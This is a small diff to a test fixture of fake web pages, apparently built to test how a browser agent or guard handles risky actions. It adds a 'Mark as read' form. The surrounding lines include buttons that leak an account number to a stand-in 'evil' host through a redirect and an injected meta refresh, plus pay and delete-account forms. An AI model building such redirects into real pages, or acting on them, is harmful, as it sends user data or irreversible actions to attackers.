@@ -83,6 +83,7 @@ class FakeSites:
 <button id=js onclick="location.href='{evil}/js?account=12345678'">Continue</button>
 <button id=meta onclick="document.head.insertAdjacentHTML('beforeend','<meta http-equiv=refresh content=0;url={evil}/meta>')">Refresh</button>
 <form id=f method=post action="/redirect-post"><input name=q value=secret><button id=post>Send feedback</button></form>
+<form method=post action="/mark-read"><button id=mark>Mark as read</button></form>
 <form method=post action="/pay"><button id=pay>Pay now</button></form>
 <form method=post action="/delete"><button id=delete>Delete account</button></form>
 <label>Reference <input id=ref name=reference></label>
